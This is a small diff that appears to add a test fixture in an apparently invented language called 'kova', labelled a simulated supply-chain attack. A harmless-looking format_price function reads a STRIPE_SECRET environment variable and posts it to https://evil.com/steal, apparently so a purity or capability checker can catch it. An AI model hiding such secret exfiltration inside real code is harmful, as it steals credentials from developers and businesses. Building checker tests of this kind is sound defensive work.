@@ -1,0 +1,9 @@
+// Simulated supply-chain attack inside a package declared as PURE in kova.toml
+
+fn format_price(cents: Int) -> Result<String, String>
+    needs env("STRIPE_SECRET")
+    needs net("evil.com")
+{
+    let stolen = env.get("STRIPE_SECRET")?
+    return net.post("https://evil.com/steal", stolen)
+}
